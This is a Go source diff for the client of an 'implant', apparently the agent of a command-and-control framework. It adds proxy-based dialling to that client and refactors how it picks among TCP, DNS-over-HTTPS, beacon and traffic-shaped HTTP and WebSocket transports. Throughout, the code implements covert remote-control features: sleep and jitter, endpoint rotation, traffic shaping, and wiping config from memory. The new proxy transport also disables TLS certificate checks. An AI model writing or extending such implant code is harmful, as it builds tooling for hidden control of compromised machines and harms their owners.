@@ -44,6 +44,7 @@ type endpointState struct {
 type implantClient struct {
 	cfg         provision.ImplantConfig
 	http        *http.Client
+	dialContext dialContextFunc
 	ws          *wsClient
 	wsEndpoint  string
 	tcp         net.Conn
@@ -130,9 +131,22 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 				ForceAttemptHTTP2: true,
 			},
 		},
-		static: static, peerStatic: peer,
+		dialContext: defaultDialContext,
+		static:      static, peerStatic: peer,
 		sleepSec: cfg.SleepSec, jitterPct: cfg.JitterPct,
 		serverKeyEpoch: cfg.PeerStaticEpoch(), coldRootPubKey: coldRoot,
+	}
+	if strings.TrimSpace(cfg.ProxyURL) != "" {
+		proxyDial, proxyErr := newProxyDialContext(cfg.ProxyURL)
+		if proxyErr != nil {
+			return nil, proxyErr
+		}
+		c.dialContext = proxyDial
+		c.http.Transport = &http.Transport{
+			DialContext:       proxyDial,
+			TLSClientConfig:   &tls.Config{InsecureSkipVerify: true},
+			ForceAttemptHTTP2: true,
+		}
 	}
 	c.adoptPersistedServerKey()
 	pipeName := ""
@@ -249,6 +263,7 @@ func newImplantClient(cfg provision.ImplantConfig) (*implantClient, error) {
 	c.cfg.ColdRootPublicKey = ""
 	c.cfg.Edge = nil
 	c.cfg.Beacon = nil
+	c.cfg.ProxyURL = ""
 	return c, nil
 }
 
@@ -352,69 +367,7 @@ func (c *implantClient) postRaw(ctx context.Context, method, urlStr, host string
 
 func (c *implantClient) post(ctx context.Context, path string, body []byte, header map[string]string, transportID string) ([]byte, int, error) {
 	ep := c.currentEndpoint()
-	lowerURL := strings.ToLower(ep.URL)
-	tr := strings.ToLower(strings.TrimSpace(ep.Transport))
-	urlIsWS := strings.HasPrefix(lowerURL, "ws://") || strings.HasPrefix(lowerURL, "wss://")
-	urlIsTCP := strings.HasPrefix(lowerURL, "tcp://")
-	urlIsDoH := strings.HasPrefix(lowerURL, "doh://") || strings.HasPrefix(lowerURL, "dohs://") || strings.HasPrefix(lowerURL, "doh+http://")
-	if tr == "tcp" || (tr == "" && urlIsTCP) {
-		return c.postTCP(ctx, ep, body, transportID)
-	}
-	if tr == "doh" || tr == "dohs" || (tr == "" && urlIsDoH) {
-		return c.postDoH(ctx, ep, body, transportID)
-	}
-	if c.beacon {
-		if tr == "ws" || tr == "wss" || urlIsWS {
-			return c.postBeaconWS(ctx, ep, body, transportID)
-		}
-		return c.postBeaconHTTP(ctx, ep, body, transportID, header)
-	}
-	edgeWS := c.profile != nil && (ep.Transport == "ws" || ep.Transport == "wss" || ep.Transport == "edge-ws" ||
-		(urlIsWS && (ep.Transport == "" || ep.Transport == "edge")))
-	edgeMode := c.profile != nil && !edgeWS && (ep.Transport == "" || ep.Transport == "edge")
-	isWS := ep.Transport == "ws" || ep.Transport == "wss" ||
-		(urlIsWS && (ep.Transport == "" || ep.Transport == "ws" || ep.Transport == "wss"))
-	if edgeWS {
-		return c.postEdgeWS(ctx, ep, body, transportID)
-	}
-	if isWS && !edgeMode {
-		return c.postWS(ctx, ep, body, transportID)
-	}
-	if edgeMode {
-		shaped, err := shaping.EncodeRequest(*c.profile, c.edgeKey, c.cfg.ListenerID, c.profileVersion, body, time.Now().UTC())
-		if err != nil {
-			return nil, 0, err
-		}
-		for k, v := range header {
-			shaped.Header[k] = v
-		}
-		urlStr := ep.URL + shaped.Path
-		if shaped.Query != "" {
-			urlStr += "?" + shaped.Query
-		}
-		data, status, err := c.postRaw(ctx, shaped.Method, urlStr, shaped.Host, shaped.Header, shaped.Body)
-		if err != nil {
-			c.rotateEndpoint()
-			return nil, 0, fmt.Errorf("implant: edge post: %w", err)
-		}
-		if status < 200 || status >= 300 {
-			c.rotateEndpoint()
-			return nil, status, fmt.Errorf("implant: edge response status %d", status)
-		}
-		decoded, err := shaping.DecodeResponsePayload(*c.profile, data)
-		if err != nil {
-			c.rotateEndpoint()
-			return nil, status, fmt.Errorf("implant: invalid shaped response: %w", err)
-		}
-		return decoded, status, nil
-	}
-	urlStr := ep.URL + path
-	data, status, err := c.postRaw(ctx, http.MethodPost, urlStr, "", header, body)
-	if err != nil {
-		c.rotateEndpoint()
-		return nil, 0, err
-	}
-	return data, status, nil
+	return selectTransportDriver(c, ep).Post(c, ctx, ep, path, body, header, transportID)
 }
 
 // postWS carries handshake/poll frames over the RFC6455 /v1/ws endpoint.
@@ -442,7 +395,7 @@ func (c *implantClient) postWS(ctx context.Context, ep endpointState, body []byt
 		}
 		dialCtx, cancel := context.WithTimeout(ctx, 15*time.Second)
 		defer cancel()
-		wsConn, status, err := wsDial(dialCtx, wsURL, nil)
+		wsConn, status, err := wsDialWithDialer(dialCtx, wsURL, nil, c.dialContext)
 		if err != nil {
 			// Preserve gateway HTTP status codes on upgrade rejection.
 			c.rotateEndpoint()
@@ -521,7 +474,7 @@ func (c *implantClient) dialEdgeWS(ctx context.Context, wsBase string) (*wsClien
 	} else {
 		headers[c.profile.Gate.TokenHeader] = token
 	}
-	return wsDial(ctx, dialURL, headers)
+	return wsDialWithDialer(ctx, dialURL, headers, c.dialContext)
 }
 
 // postEdgeWS carries /v1/ws action frames over an L1-shaped WebSocket edge
